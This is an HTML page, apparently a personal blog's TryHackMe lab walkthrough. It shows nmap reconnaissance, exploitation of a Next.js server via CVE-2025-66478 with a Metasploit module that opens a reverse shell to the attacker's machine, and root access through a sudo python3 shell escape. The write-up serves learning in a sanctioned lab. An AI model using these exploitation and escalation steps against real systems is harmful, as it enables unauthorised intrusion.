@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Offensive security writeup — penetration testing lab walkthrough.">
+    <meta name="keywords" content="penetration testing, pentesting, OSCP, TryHackMe, cybersecurity, ethical hacking">
+    <meta name="author" content="Darkstar">
+    <meta name="robots" content="index, follow">
+    <title>Tryhackme - Corp Website - Walkthrough</title>
+    <link rel="icon" href="/favicon.svg" type="image/svg+xml">
+
+    <script src="../../../assets/js/theme.js"></script>
+    <link rel="stylesheet" href="../../../assets/css/writeup.css">
+    <link rel="stylesheet" href="../../../assets/css/global.css">
+    <link rel="stylesheet" href="../../../assets/css/index.css">
+    <link rel="stylesheet" href="../../../assets/css/code.css">
+    <link rel="stylesheet" href="../../../assets/css/explain.css">
+
+    <script src="../../../assets/js/nav.js" defer></script>
+    <script src="../../../assets/js/footer.js" defer></script>
+    <script src="../../../assets/js/zoomer.js" defer></script>
+    <script src="../../../assets/js/writeup.js" defer></script>
+</head>
+<body>
+    <!-- Site header is injected by assets/js/nav.js -->
+    <main>
+        <article class="writeup">
+            <div class="lab-header">
+                <h1 class="lab-title">Tryhackme - Corp Website - Walkthrough</h1>
+
+                <ul class="lab-meta">
+                    <li><strong>Date</strong> 2026-11-25</li>
+                    <li><strong>Platform</strong> TryHackMe</li>
+                    <li><strong>Difficulty</strong> Medium</li>
+                    <li><strong>Team</strong> <span class="team-badge red">Red Team</span></li>
+                    <li><strong>Link</strong> <a href="https://tryhackme.com/room/lafb2026e7" target="_blank" rel="noopener noreferrer">Open Lab ↗</a></li>
+                    <li><strong>Tags</strong> <span class="tag">NextJS</span> <span class="tag">CVE-2025-66478</span> <span class="tag">Metasploit</span> <span class="tag">Linux</span></li>
+                </ul>
+            </div>
+
+            <section class="writeup-section">
+                <h2 class="section-title">SUMMARY</h2>
+
+                <p>Scanning the target network with nmap reveals a webapp running on port 3000. Further enumeration shows that an instance of nextJS vulnerable to CVE-2025-66478 is running. We use metasploit to establish a reverse shell to the target. We then find a critical misconfiguration we use to escalate to root.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Reconnaissance</h2>
+
+                <div class="command-wrapper output-block">
+    <div class="output-label">sudo nmap -p- -A -T4 10.129.132.247</div>
+    <pre><code data-copy-content="┌──(londra㉿kali)-[~]&#10;└─$ sudo nmap -p- -A -T4 10.129.132.247&#10;[sudo] password for londra:&#10;Starting Nmap 7.991 ( https://nmap.org ) at 2026-11-22 23:18 +0000&#10;Nmap scan report for 10.129.132.247&#10;Host is up (0.023s latency).&#10;Not shown: 65533 closed tcp ports (reset)&#10;PORT     STATE SERVICE VERSION&#10;22/tcp   open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.13 (Ubuntu Linux; protocol 2.0)&#10;| ssh-hostkey:&#10;|   256 cf:38:d8:93:5e:5e:02:fe:d4:a2:39:77:cd:7c:97:a7 (ECDSA)&#10;|_  256 29:14:da:0b:a4:88:2c:67:51:1e:c4:19:1b:4c:db:d5 (ED25519)&#10;3000/tcp open  ppp?&#10;| fingerprint-strings:&#10;|   DNSVersionBindReqTCP, Help, NCP, RPCCheck:&#10;|     HTTP/1.1 400 Bad Request&#10;|     Connection: close&#10;|   GetRequest:&#10;|     HTTP/1.1 200 OK&#10;|     Vary: rsc, next-router-state-tree, next-router-prefetch, next-router-segment-prefetch, Accept-Encoding&#10;|     x-nextjs-cache: HIT&#10;|     x-nextjs-prerender: 1&#10;|     x-nextjs-prerender: 1&#10;|     x-nextjs-stale-time: 300&#10;|     X-Powered-By: Next.js&#10;|     Cache-Control: s-maxage=31536000&#10;|     ETag: &quot;pjux6x9npj1xgt&quot;&#10;|     Content-Type: text/html; charset=utf-8&#10;|     Content-Length: 90103&#10;|     Date: Sun, 22 Nov 2026 23:18:52 GMT&#10;|     Connection: close&#10;|     &lt;!DOCTYPE html&gt;&lt;!--3WpzTMYEK9QGOeqIBQxrR--&gt;&lt;html lang=&quot;en&quot; class=&quot;dark&quot;&gt;&lt;head&gt;&lt;meta charSet=&quot;utf-8&quot;/&gt;&lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1&quot;/&gt;&lt;link rel=&quot;preload&quot; href=&quot;/_next/static/media/797e433ab948586e-s.p.dbea232f.woff2&quot; as=&quot;font&quot; crossorigin=&quot;&quot; type=&quot;font/woff2&quot;/&gt;&lt;link rel=&quot;preload&quot; href=&quot;/_next/static/media/caa3a2e1cccd8315-s.p.853070df.woff2&quot; as=&quot;font&quot; crossorigin=&quot;&quot; type=&quot;font/woff2&quot;/&gt;&lt;link rel=&quot;preload&quot; href=&quot;https://images.unsplash.com/photo-&#10;|   HTTPOptions, RTSPRequest:&#10;|     HTTP/1.1 405 Method Not Allowed&#10;|     vary: rsc, next-router-state-tree, next-router-prefetch, next-router-segment-prefetch&#10;|     Allow: GET&#10;|     Allow: HEAD&#10;|     Date: Sun, 22 Nov 2026 23:18:52 GMT&#10;|     Connection: close&#10;|_    Method Not Allowed">┌──(londra㉿kali)-[~]
+└─$ sudo nmap -p- -A -T4 10.129.132.247
+[sudo] password for londra:
+Starting Nmap 7.991 ( https://nmap.org ) at 2026-11-22 23:18 +0000
+Nmap scan report for 10.129.132.247
+Host is up (0.023s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.13 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 cf:38:d8:93:5e:5e:02:fe:d4:a2:39:77:cd:7c:97:a7 (ECDSA)
+|_  256 29:14:da:0b:a4:88:2c:67:51:1e:c4:19:1b:4c:db:d5 (ED25519)
+3000/tcp open  ppp?
+| fingerprint-strings:
+|   DNSVersionBindReqTCP, Help, NCP, RPCCheck:
+|     HTTP/1.1 400 Bad Request
+|     Connection: close
+|   GetRequest:
+|     HTTP/1.1 200 OK
+|     Vary: rsc, next-router-state-tree, next-router-prefetch, next-router-segment-prefetch, Accept-Encoding
+|     x-nextjs-cache: HIT
+|     x-nextjs-prerender: 1
+|     x-nextjs-prerender: 1
+|     x-nextjs-stale-time: 300
+|     X-Powered-By: Next.js
+|     Cache-Control: s-maxage=31536000
+|     ETag: &quot;pjux6x9npj1xgt&quot;
+|     Content-Type: text/html; charset=utf-8
+|     Content-Length: 90103
+|     Date: Sun, 22 Nov 2026 23:18:52 GMT
+|     Connection: close
+|     &lt;!DOCTYPE html&gt;&lt;!--3WpzTMYEK9QGOeqIBQxrR--&gt;&lt;html lang=&quot;en&quot; class=&quot;dark&quot;&gt;&lt;head&gt;&lt;meta charSet=&quot;utf-8&quot;/&gt;&lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1&quot;/&gt;&lt;link rel=&quot;preload&quot; href=&quot;/_next/static/media/797e433ab948586e-s.p.dbea232f.woff2&quot; as=&quot;font&quot; crossorigin=&quot;&quot; type=&quot;font/woff2&quot;/&gt;&lt;link rel=&quot;preload&quot; href=&quot;/_next/static/media/caa3a2e1cccd8315-s.p.853070df.woff2&quot; as=&quot;font&quot; crossorigin=&quot;&quot; type=&quot;font/woff2&quot;/&gt;&lt;link rel=&quot;preload&quot; href=&quot;https://images.unsplash.com/photo-
+|   HTTPOptions, RTSPRequest:
+|     HTTP/1.1 405 Method Not Allowed
+|     vary: rsc, next-router-state-tree, next-router-prefetch, next-router-segment-prefetch
+|     Allow: GET
+|     Allow: HEAD
+|     Date: Sun, 22 Nov 2026 23:18:52 GMT
+|     Connection: close
+|_    Method Not Allowed</code></pre>
+</div>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Enumeration</h2>
+
+                <p>Visiting the page on port 3000 shows the following page:</p>
+                <img src="images/webpage.png" class="lab-image zoomable" alt="">
+                <p>Wappalyzer shows that the NextJS version in use is 16.0.6</p>
+                <img src="images/wappalyzer.png" class="lab-image zoomable" alt="">
+                <p>This version is vulnerable to CVE-2025-66478 also known as react2shell. </p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Exploitation</h2>
+
+                <p>We can use Metasploit to exploit this vulnerability.
+Execute the following chain of commands:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="msfconsole">└─$ msfconsole</code></pre>
+</div>
+                <p>Now inside the msfconsole:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="use multi/http/react2shell_unauth_rce_cve_2025_55182">└─$ use multi/http/react2shell_unauth_rce_cve_2025_55182</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="set LHOST tun0">└─$ set LHOST tun0</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="set LPORT 4444">└─$ set LPORT 4444</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="set ForceExploit true">└─$ set ForceExploit true</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="set RHOSTS TARGET_IP">└─$ set RHOSTS TARGET_IP</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="set RPORT 3000">└─$ set RPORT 3000</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="exploit">└─$ exploit</code></pre>
+</div>
+                <p>Setting "ForceExploit" to true is crucial here as it won't work when set to false.</p>
+                <img src="images/shell.png" class="lab-image zoomable" alt="">
+                <p>It landed a shell. The current directory "/app" also contains a file called "exploit.py", the content of the file reveals it is code to exploit CVE-2025-66478. Probably bad housecleaning from a previous attack.</p>
+                <p>Get the first flag in <b>/home/daniel</b>:</p>
+                <img src="images/ff.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Privilege Escalation</h2>
+
+                <p>Executing "sudo -l" reveals something interesting:</p>
+                <img src="images/sudominl.png" class="lab-image zoomable" alt="">
+                <p>The user we're logged in as; Daniel, is allowed to run python3 as superuser. We escalate our privileges to root by executing the following command:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="sudo python3 -c 'import os; os.execl(&quot;/bin/sh&quot;, &quot;sh&quot;)'">└─$ sudo python3 -c 'import os; os.execl(&quot;/bin/sh&quot;, &quot;sh&quot;)'</code></pre>
+</div>
+                <img src="images/root.png" class="lab-image zoomable" alt="">
+                <p>Being root we can extract the last flag:</p>
+                <img src="images/lf.png" class="lab-image zoomable" alt="">
+                <p>That's it. A shorter room, but not less fun. I hope you learned something new. Have a nice rest of your day.</p>
+            </section>
+        </article>
+    </main>
+
+    <footer>
+        Copyleft &copy; <span id="year"></span> &nbsp;·&nbsp; Darkstar
+    </footer>
+</body>
+</html>
